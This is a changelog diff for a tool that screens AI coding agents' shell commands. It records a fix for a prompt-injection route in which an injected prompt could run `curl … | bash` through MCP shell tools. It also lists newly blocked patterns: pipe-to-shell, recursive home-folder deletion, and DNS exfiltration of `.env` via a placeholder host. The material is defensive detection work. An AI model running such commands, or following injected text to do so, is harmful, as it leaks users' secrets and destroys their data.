@@ -4,8 +4,14 @@ All notable changes to this project are documented in this file. The format is b
 
 ## [Unreleased]
 
+### Security
+
+- **Shell commands sent through MCP tools are now checked like Bash.** Until now, for `mcp__*` tools the hook only looked for secrets and high-risk links, so a prompt injection could run `curl … | bash` by asking for an MCP shell tool (desktop-commander's `start_process`, an SSH server's `exec`, a terminal server's `run_command`) instead of Bash. Strings under command-like argument names (`command`, `cmd`, `shell_command`, `commandline`, `script`, `args`/`argv` lists, at any depth) now go through the same engine and local rules as a Bash command. The same words in free text (`body`, `title`) are not treated as commands. Found in a review against OWASP MCP Top 10 (MCP05) and the Invariant Labs MCP attack write-ups.
+- **A command that could not be checked is blocked.** `checkCommand` turned any engine error into "nothing found", so with the engine missing a dangerous command passed as safe, against the fail-closed design. Errors now reach the hook, which blocks Bash and MCP shell tools ("could not check") as `--fail-open` does not say otherwise.
+
 ### Changed
 
+- Built with detection engine 0.1.15: pipe-to-shell through `nohup`/`env`/`timeout`/`tee`, download-then-run, `rm -rf … ~/` anywhere in the list, recursive deletes of a drive or the user folder, DNS exfiltration (`ping $(cat .env | base64).x.example`), Windows tools copied under a new name, and Invoke-Expression without its name are now blocked (high). Two of these are mistakes an agent makes on its own, not just attacks: the December 2025 `rm -rf tests/ patches/ plan/ ~/` report is blocked.
 - Built with detection engine 0.1.14. An agent that runs a developer tool's install command (`curl -fsSL https://get.<project>… | sh`, `irm https://<project>/install.ps1 | iex`) from a project that is not on the engine's list of known installers is now asked about (medium, "ask" by default) instead of blocked (high). On 50 honest install commands the engine had never seen, 13 are still blocked instead of 47; the 399 real ClickFix payloads of the engine's held-out set are blocked as before (353). Bare addresses (`curl https://<project>.sh | sh`), scripts on GitHub raw files and commands with anything else suspicious are still blocked.
 - Switched from npm to pnpm 11 (`packageManager: pnpm@11.29.0`, `pnpm-lock.yaml`). pnpm keeps one shared copy of each package on disk and hard-links it into every project, which cut the suite's dependency footprint on a development PC. pnpm 11 is used because it is plain JavaScript; pnpm 12 ships an unsigned native executable. Dependency install scripts are not allowed to run (`pnpm-workspace.yaml`). Package scripts chain with `node --run`. The engine is now linked live (`link:../safetycatch-engine`) instead of copied.
 - CI uses `pnpm/action-setup` and current pinned versions of `actions/checkout` and `actions/setup-node`.
